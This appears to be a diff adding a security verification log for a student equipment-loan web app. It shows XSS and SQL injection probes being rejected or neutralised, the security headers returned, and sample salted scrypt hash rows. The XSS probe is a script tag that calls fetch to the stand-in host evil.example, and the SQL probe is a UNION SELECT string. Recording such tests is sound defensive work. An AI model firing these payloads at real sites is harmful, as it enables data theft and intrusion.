@@ -1,0 +1,76 @@
+================================================================================
+VERIFIED SECURITY CONTROLS — XSS, SQL INJECTION, SCRYPT HASHES & HEADERS
+================================================================================
+--- 1. Server-Side XSS Script Payload Rejection (HTTP 400 UNSAFE_INPUT) ---
+>>> REQUEST: POST /api/loans HTTP/1.1
+Host: localhost
+Accept: application/json
+Content-Type: application/json
+
+{
+  "studentName": "<script>fetch(\"https://evil.example/steal\")</script>",
+  "studentId": "241897",
+  "universityEmail": "ramy.emad1@msa.edu.eg",
+  "courseCode": "CSE5531",
+  "equipmentId": 4,
+  "quantity": 1,
+  "expectedReturnDate": "2026-12-10"
+}
+
+<<< RESPONSE: HTTP/1.1 400 Bad Request
+content-type: application/json; charset=utf-8
+content-security-policy: default-src 'self'; script-src 'self'; style-src 'self'; img-src 'self' data:; font-src 'self'; connect-src 'self'; object-src 'none'; frame-ancestors 'none'; base-uri 'self'; form-action 'self'
+x-content-type-options: nosniff
+x-frame-options: DENY
+referrer-policy: strict-origin-when-cross-origin
+
+{
+  "error": "BadRequest",
+  "code": "UNSAFE_INPUT",
+  "message": "Executable HTML/script content is not permitted in form fields.",
+  "details": [
+    {
+      "field": "payload",
+      "message": "Unsafe markup or script pattern detected."
+    }
+  ]
+}
+
+--- 2. Parameterized SQL Injection Attempt Treated as Literal Search ---
+>>> REQUEST: GET /api/equipment?q='%20UNION%20SELECT%201%2C2%2C3%2C4%2C5%2C6%2C7%2C8%2C9%2C10%2C11%2C12%20-- HTTP/1.1
+Host: localhost
+Accept: application/json
+
+<<< RESPONSE: HTTP/1.1 200 OK
+content-type: application/json; charset=utf-8
+content-security-policy: default-src 'self'; script-src 'self'; style-src 'self'; img-src 'self' data:; font-src 'self'; connect-src 'self'; object-src 'none'; frame-ancestors 'none'; base-uri 'self'; form-action 'self'
+x-content-type-options: nosniff
+x-frame-options: DENY
+referrer-policy: strict-origin-when-cross-origin
+
+[]
+
+--- 3. Salted crypto.scrypt Password Hashes in SQLite staff_users Table ---
+[
+  {
+    "id": 1,
+    "username": "tech.b204",
+    "role": "staff",
+    "password_salt": "901ac221b364b19bd5ac4ed006ea430c",
+    "scrypt_hash_preview": "00c933ccc52963bb08da0a446e6a357012ba...[128 hex total]"
+  },
+  {
+    "id": 2,
+    "username": "tech.c110",
+    "role": "staff",
+    "password_salt": "039d4a05cc025b6f92754e220a0db4ce",
+    "scrypt_hash_preview": "6f44d8cccd11a2a9c8f292254dd662fa40bd...[128 hex total]"
+  },
+  {
+    "id": 3,
+    "username": "student.demo",
+    "role": "student",
+    "password_salt": "8c91c352b939576d29c89ef0e4a02af2",
+    "scrypt_hash_preview": "ceab2f3160de091bbf03daf07dd7715854ea...[128 hex total]"
+  }
+]
